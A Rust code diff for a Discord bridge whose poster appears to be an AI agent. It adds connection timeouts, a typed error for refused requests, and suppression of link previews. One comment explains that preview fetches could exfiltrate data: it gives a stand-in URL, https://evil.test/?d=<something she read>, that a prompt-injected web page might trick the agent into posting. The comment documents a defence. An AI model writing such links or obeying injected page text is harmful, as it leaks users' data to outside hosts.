@@ -19,6 +19,25 @@ use tokio_tungstenite::tungstenite::Message;
 const USER_AGENT: &str = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) discord/1.0.9210 Chrome/134.0.6998.205 Electron/35.3.0 Safari/537.36";
 const BOT_AGENT: &str = "DiscordBot (https://github.com/jacob-dash/Nova, 0.1.0)";
 const DISCORD_EPOCH: u64 = 1_420_070_400_000;
+const CONNECT_WAIT: Duration = Duration::from_secs(20); // a gateway connection not open by then counts as failed
+const HELLO_WAIT: Duration = Duration::from_secs(20); // and so does one that is open and says nothing
+
+/// Discord answered a request and said no: the status it gave and its reason.
+/// Kept apart from "could not be reached", so a caller can tell a message
+/// Discord will never take from one worth sending again.
+#[derive(Debug)]
+pub struct Refused {
+    pub status: u16,
+    pub message: String,
+}
+
+impl std::fmt::Display for Refused {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        write!(f, "{} {}", self.status, self.message)
+    }
+}
+
+impl std::error::Error for Refused {}
 
 /// What the bridge needs to know of a channel.
 #[derive(Clone, Default)]
@@ -176,7 +195,7 @@ impl Account {
                 continue;
             }
             if !status.is_success() {
-                return Err(anyhow!("{} {}", status.as_u16(), value["message"].as_str().unwrap_or("Discord refused it")));
+                return Err(Refused { status: status.as_u16(), message: value["message"].as_str().unwrap_or("Discord refused it").to_string() }.into());
             }
             return Ok(value);
         }
@@ -186,7 +205,11 @@ impl Account {
     fn message(content: &str, _quiet: bool) -> Value {
         // Nobody is pinged by anything she posts: lookup results and her own
         // words can hold any text, @everyone included. A DM still notifies.
-        json!({ "content": content, "tts": false, "nonce": nonce(), "flags": 0, "allowed_mentions": { "parse": [] } })
+        // No link previews (flag 4, SUPPRESS_EMBEDS): Discord's servers fetch every link in a
+        // message to build one, so a link a web page talked her into writing
+        // (https://evil.test/?d=<something she read>) would deliver its data without any tool
+        // running. The link itself stays clickable.
+        json!({ "content": content, "tts": false, "nonce": nonce(), "flags": 4, "allowed_mentions": { "parse": [] } })
     }
 
     pub async fn send(&self, channel: &str, content: &str, quiet: bool) -> Result<()> {
@@ -296,11 +319,16 @@ pub async fn run_gateway(account: Rc<Account>, intents: Option<u64>, status: Str
         let version = if account.bot { 10 } else { 9 };
         let host = if session.id.is_empty() || session.resume.is_empty() { "wss://gateway.discord.gg".to_string() } else { session.resume.clone() };
         let url = format!("{}/?v={version}&encoding=json", host.trim_end_matches('/'));
-        let socket = match tokio_tungstenite::connect_async(url.as_str()).await {
-            Ok((socket, _)) => socket,
-            Err(e) => {
+        // A connection that never finishes opening is a failed one: tried again like any other.
+        let socket = match tokio::time::timeout(CONNECT_WAIT, tokio_tungstenite::connect_async(url.as_str())).await {
+            Ok(Ok((socket, _))) => socket,
+            failed => {
+                let why = match failed {
+                    Ok(Err(e)) => e.to_string(),
+                    _ => format!("no answer in {} s", CONNECT_WAIT.as_secs()),
+                };
                 if fails == 0 {
-                    log!("{} connection: could not reach Discord ({e}); trying again", if account.bot { "bot" } else { "call account" });
+                    log!("{} connection: could not reach Discord ({why}); trying again", if account.bot { "bot" } else { "call account" });
                 }
                 fails += 1;
                 tokio::time::sleep(Duration::from_secs((5 * fails as u64).min(60))).await;
@@ -313,6 +341,7 @@ pub async fn run_gateway(account: Rc<Account>, intents: Option<u64>, status: Str
         let mut acked = true;
         let mut fresh = false; // Discord threw the session away: sign in anew
         let mut closed: Option<u16> = None;
+        let hello_by = Instant::now() + HELLO_WAIT;
         macro_rules! send {
             ($value:expr) => {
                 if sink.send(Message::Text($value.to_string().into())).await.is_err() {
@@ -328,6 +357,8 @@ pub async fn run_gateway(account: Rc<Account>, intents: Option<u64>, status: Str
                     next_beat = Instant::now() + beat.unwrap();
                     send!(json!({ "op": 1, "d": session.seq }));
                 }
+                // Open, but Discord never said Hello: nothing would ever come of it.
+                _ = tokio::time::sleep_until(hello_by), if beat.is_none() => break,
                 frame = stream.next() => {
                     let text = match frame {
                         Some(Ok(Message::Text(text))) => text,
